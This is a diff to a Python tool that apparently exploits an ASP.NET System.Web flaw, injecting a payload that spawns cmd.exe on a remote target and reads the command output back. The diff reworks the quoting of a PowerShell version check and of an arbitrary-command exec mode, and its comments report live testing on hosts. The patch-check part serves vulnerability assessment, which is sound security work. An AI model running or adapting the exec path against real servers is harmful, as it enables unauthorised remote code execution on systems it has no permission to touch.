@@ -862,25 +862,35 @@ FIXED_4_8_1 = (4, 8, 9366, 0) # 4.8.1 branch fixed build
 # build is 4.8.10011.x rather than 4.8.9366.0.
 FIXED_4_8_10011 = (4, 8, 10011, 0)
 _VER_RE = re.compile(r"\b(\d{1,2})\.(\d{1,6})\.(\d{1,6})\.(\d{1,6})\b")
-_OSBUILD_RE = re.compile(r"OSBUILD=(\d+)")
+# OSBUILD is emitted as a bare token, then the build number on the next line.
+_OSBUILD_RE = re.compile(r"OSBUILD\s*\r?\n\s*(\d+)")
 
 # Reads the FileVersion of both the 64-bit and 32-bit System.Web.dll. PowerShell
 # is used because the wmic path needs a `where "name='...'"` clause that cmd.exe
 # strips of its quotes (live-tested: wmic -> "Invalid query"). No embedded ASCII
 # double quotes are used, so cmd.exe passes the argument through intact.
 PATCH_CMD = (
-    # Reads BOTH runtime branches. The 3.5 fix ships in v2.0.50727\System.Web.dll and
-    # the 4.x fix in v4.0.30319, so reading only the 4.x copy assesses the wrong file
-    # on a host whose exposure is the 3.5 pipeline. The OS build is emitted because the
-    # 3.5 fixed revision differs per Windows version (see _35_FIX_BY_OS).
+    # Quote-free ON PURPOSE. An earlier revision used single quotes ('OSBUILD=' and
+    # quoted paths) and a foreach(){...} block; on a live host that produced a 500 on
+    # the read-back and no output at all. This command is itself embedded in the
+    # injected payload, so shell/quoting layers compose badly. Paths here contain no
+    # spaces, so no quoting is needed; OSBUILD is emitted as a bare token followed by
+    # the build number on the next line, which needs no quotes either.
+    #
+    # Reads BOTH runtime branches: the 3.5 fix ships in v2.0.50727\System.Web.dll and
+    # the 4.x fix in v4.0.30319. The OS build is emitted because the 3.5 fixed
+    # revision differs per Windows version (see _35_FIX_BY_OS).
     "powershell -nop -c "
-    "Write-Output ('OSBUILD=' + (Get-CimInstance Win32_OperatingSystem).BuildNumber);"
-    "foreach($p in @("
-    "'C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\System.Web.dll',"
-    "'C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\System.Web.dll',"
-    "'C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Web.dll',"
-    "'C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\System.Web.dll'))"
-    "{ if(Test-Path $p){ Write-Output ($p + '=' + (Get-Item $p).VersionInfo.FileVersion) } }"
+    "Write-Output OSBUILD;"
+    "(Get-CimInstance Win32_OperatingSystem).BuildNumber;"
+    "(Get-Item C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\System.Web.dll)"
+    ".VersionInfo.FileVersion;"
+    "(Get-Item C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\System.Web.dll)"
+    ".VersionInfo.FileVersion;"
+    "(Get-Item C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Web.dll)"
+    ".VersionInfo.FileVersion;"
+    "(Get-Item C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\System.Web.dll)"
+    ".VersionInfo.FileVersion"
 )
 PATCH_OUT_DEFAULT = "C:\\Windows\\Temp\\nrs_ver.txt"
 
@@ -2191,7 +2201,10 @@ def run_exec(args):
     request 2 reads <tmp> back through the --read path and prints the output.
     Returns 1 when the read-back carried the marker (output present)."""
     outfile = args.exec_out
-    spawn_args = "/c (" + args.exec_cmd + ") > " + outfile + " 2>&1"
+    # As with --patch-check: wrap only if there is an '&' chain, or the command's
+    # own parentheses get read as cmd grouping.
+    spawn_args = "/c " + (("(" + args.exec_cmd + ")") if "&" in args.exec_cmd
+                             else args.exec_cmd) + " > " + outfile + " 2>&1"
     for name in target_names(args):
         print("EXEC target=%s winsxs=%s cmd=%s tmp=%s" % (args.target, name, args.exec_cmd, outfile))
         spawn = _spawn_exec(args, name, spawn_args)
@@ -2404,7 +2417,14 @@ def run_patch_check(args):
     Exit codes: 0 PATCHED, 1 UNPATCHED, 2 UNKNOWN (exec could not run, e.g. a
     process-sandboxed host)."""
     outfile = args.patch_out
-    spawn_args = "/c (" + PATCH_CMD + ") > " + outfile + " 2>&1"
+    # Wrap ONLY when there is an '&' chain to protect. Unconditional wrapping broke
+    # this: the command's own parentheses -- e.g. (Get-Item X).VersionInfo -- get
+    # parsed by cmd as its OWN grouping, and the read-back returned 500 with no
+    # output. Caught by running it against a live host; --patch-check had worked
+    # before the wrap. A single command needs no parentheses for the redirect to
+    # apply to the whole thing.
+    spawn_args = "/c " + (("(" + PATCH_CMD + ")") if "&" in PATCH_CMD else PATCH_CMD) \
+                 + " > " + outfile + " 2>&1"
     result = {"target": args.target, "winsxs": None, "version": None, "versions": [],
               "raw": None, "verdict": "UNKNOWN", "branch": "unknown", "note": ""}
     for name in list(target_names(args))[:max(1, args.patch_names)]:
